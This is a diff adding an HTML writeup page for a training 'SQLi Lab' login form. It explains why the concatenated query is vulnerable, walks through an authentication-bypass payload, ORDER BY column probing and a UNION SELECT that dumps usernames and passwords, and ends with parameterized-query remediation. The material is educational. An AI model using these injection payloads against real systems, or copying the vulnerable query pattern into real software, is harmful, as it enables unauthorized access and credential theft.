@@ -1,0 +1,272 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SQLi Lab - Writeup</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', sans-serif;
+            background: #ffffff;
+            color: #1a1a2e;
+            line-height: 1.8;
+        }
+
+        .header {
+            background: #f7f7fb;
+            border-bottom: 1px solid #d0d0e0;
+            padding: 20px 40px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .header a {
+            color: #0077a3;
+            text-decoration: none;
+            font-weight: bold;
+            font-size: 18px;
+        }
+
+        .header nav a {
+            font-size: 14px;
+            font-weight: normal;
+            margin-left: 24px;
+            color: #666;
+            transition: color 0.2s;
+        }
+
+        .header nav a:hover {
+            color: #0077a3;
+        }
+
+        .content {
+            max-width: 720px;
+            margin: 0 auto;
+            padding: 48px 24px 80px;
+        }
+
+        h1 {
+            font-size: 32px;
+            color: #1a1a2e;
+            margin-bottom: 8px;
+        }
+
+        .meta {
+            font-size: 14px;
+            color: #999;
+            margin-bottom: 40px;
+        }
+
+        .tag {
+            display: inline-block;
+            background: #e3f4fa;
+            color: #0077a3;
+            font-size: 12px;
+            padding: 3px 10px;
+            border-radius: 4px;
+            margin-right: 6px;
+        }
+
+        h2 {
+            font-size: 20px;
+            color: #1a1a2e;
+            margin-top: 40px;
+            margin-bottom: 12px;
+            padding-bottom: 6px;
+            border-bottom: 1px solid #d0d0e0;
+        }
+
+        p {
+            margin-bottom: 16px;
+            color: #444;
+        }
+
+        code {
+            font-family: 'Consolas', 'Courier New', monospace;
+            background: #f0f0f5;
+            color: #0077a3;
+            padding: 2px 6px;
+            border-radius: 4px;
+            font-size: 14px;
+        }
+
+        pre {
+            background: #f5f5fa;
+            border: 1px solid #d0d0e0;
+            border-radius: 8px;
+            padding: 20px;
+            margin-bottom: 20px;
+            overflow-x: auto;
+            font-family: 'Consolas', 'Courier New', monospace;
+            font-size: 14px;
+            line-height: 1.6;
+            color: #2a3550;
+        }
+
+        .step {
+            background: #f7f7fb;
+            border: 1px solid #d0d0e0;
+            border-radius: 10px;
+            padding: 24px;
+            margin-bottom: 20px;
+        }
+
+        .step-number {
+            display: inline-block;
+            background: #00b8d9;
+            color: #ffffff;
+            font-size: 12px;
+            font-weight: bold;
+            width: 24px;
+            height: 24px;
+            line-height: 24px;
+            text-align: center;
+            border-radius: 50%;
+            margin-right: 8px;
+        }
+
+        .step h3 {
+            display: inline;
+            font-size: 16px;
+            color: #1a1a2e;
+        }
+
+        .step p {
+            margin-top: 12px;
+            margin-bottom: 12px;
+        }
+
+        .result {
+            background: #e7f7ee;
+            border: 1px solid #b6e3c8;
+            border-radius: 8px;
+            padding: 16px 20px;
+            margin-bottom: 20px;
+            color: #1f7d47;
+            font-family: 'Consolas', 'Courier New', monospace;
+            font-size: 14px;
+        }
+
+        .warning {
+            background: #fdf4e0;
+            border: 1px solid #f0d59a;
+            border-radius: 8px;
+            padding: 16px 20px;
+            margin-bottom: 20px;
+            color: #b3791a;
+            font-size: 14px;
+        }
+
+        .back {
+            display: inline-block;
+            margin-top: 32px;
+            color: #0077a3;
+            text-decoration: none;
+            font-size: 14px;
+        }
+
+        .back:hover {
+            text-decoration: underline;
+        }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <a href="/">SQLi Lab</a>
+        <nav>
+            <a href="/">Home</a>
+            <a href="/login">Login</a>
+        </nav>
+    </div>
+
+    <div class="content">
+        <h1>Login Bypass — Writeup</h1>
+        <div class="meta">
+            <span class="tag">Authentication Bypass</span>
+            <span class="tag">Error-based</span>
+            <span class="tag">Union</span>
+        </div>
+
+        <h2>Overview</h2>
+        <p>
+            The login form is vulnerable to SQL Injection because user input
+            is directly concatenated into the SQL query without sanitization
+            or parameterized queries.
+        </p>
+
+        <h2>Vulnerable Code</h2>
+        <p>The backend constructs the query like this:</p>
+        <pre>query = "SELECT * FROM users WHERE username='" + username + "' AND password='" + password + "'"</pre>
+        <p>
+            Since the input is inserted directly into the query string,
+            an attacker can manipulate the SQL logic by injecting special characters.
+        </p>
+
+        <h2>Exploitation</h2>
+
+        <div class="step">
+            <span class="step-number">1</span>
+            <h3>Authentication Bypass</h3>
+            <p>Enter the following payload in the username field:</p>
+            <pre>' OR '1'='1' -- </pre>
+            <p>The resulting query becomes:</p>
+            <pre>SELECT * FROM users WHERE username='' OR '1'='1' -- ' AND password=''</pre>
+            <p>
+                The condition <code>'1'='1'</code> is always true, and
+                <code>--</code> comments out the password check.
+                This returns the first user in the table (usually admin).
+            </p>
+            <div class="result">✓ Logged in as: admin</div>
+        </div>
+
+        <div class="step">
+            <span class="step-number">2</span>
+            <h3>Determine Column Count</h3>
+            <p>Use <code>ORDER BY</code> to find how many columns the query returns:</p>
+            <pre>' ORDER BY 1 --     → OK
+' ORDER BY 2 --     → OK
+' ORDER BY 3 --     → OK
+' ORDER BY 4 --     → Error</pre>
+            <p>The query has <strong>3 columns</strong>.</p>
+        </div>
+
+        <div class="step">
+            <span class="step-number">3</span>
+            <h3>Extract Data with UNION</h3>
+            <p>Now use a UNION query to pull data from the database:</p>
+            <pre>' UNION SELECT username, password, email FROM users -- </pre>
+            <div class="result">
+admin  | admin123    | admin@example.com
+taro   | password    | taro@example.com
+hanako | secret123   | hanako@example.com
+            </div>
+        </div>
+
+        <h2>Remediation</h2>
+        <p>Use parameterized queries to prevent SQL Injection:</p>
+        <pre>cursor.execute(
+    "SELECT * FROM users WHERE username=%s AND password=%s",
+    (username, password)
+)</pre>
+        <p>
+            With parameterized queries, user input is treated as data,
+            not as part of the SQL command. The database driver handles
+            escaping automatically.
+        </p>
+
+        <div class="warning">
+            ⚠ Never concatenate user input into SQL queries.
+            Always use parameterized queries or an ORM.
+        </div>
+
+        <a href="/" class="back">← Back to Home</a>
+    </div>
+</body>
+</html>
